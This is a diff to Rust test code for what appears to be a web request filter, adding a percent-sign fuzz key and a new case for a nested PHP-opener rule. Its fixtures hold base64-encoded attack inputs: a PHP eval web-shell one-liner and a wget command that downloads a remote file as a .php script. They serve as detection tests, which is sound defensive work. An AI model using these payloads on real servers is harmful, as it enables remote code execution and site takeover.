@@ -1264,7 +1264,7 @@ fn nested(g: &Gen) -> Req {
     }
     let mut r = req(g, &["POST", "POST", "POST", "GET"], pick(g, &["/", "/index.php"]));
     if g.next(2) == 0 {
-        fill(g, &mut r, vec![(pick(g, &["a", "data", "x[y]"]).into(), v)]);
+        fill(g, &mut r, vec![(pick(g, &["a", "data", "x[y]", "%%%%%%%%%"]).into(), v)]);
         return r;
     }
     let slashes = g.next(3) == 0;
@@ -1397,6 +1397,7 @@ fn by_hand() {
         // {"a":"PD9waHAgZXZhbCgkX1BPU1RbMV0pOw=="}, as a field, in the query and in JSON
         (post("/", "", &format!("a={TWICE}")), "338=NESTED_PHP_OPENER"),
         (post("/", &format!("a={TWICE}"), ""), "338=NESTED_PHP_OPENER"),
+        (post("/", &format!("{}={TWICE}", "%".repeat(30)), ""), "338=NESTED_PHP_OPENER"),
         (Req { headers: vec![("Content-Type", b"application/json".to_vec())], ..post("/", "", &format!("{{\"a\":\"{TWICE}\"}}")) }, "338=NESTED_PHP_OPENER"),
         (post("/", "", "a=d2dldCAtTyBhLnBocCBodHRwOi8vYS5nci94LnR4dA=="), "338=NESTED_SHELL_FETCH_TO_EXEC"),
         // JSON that is no list and no object
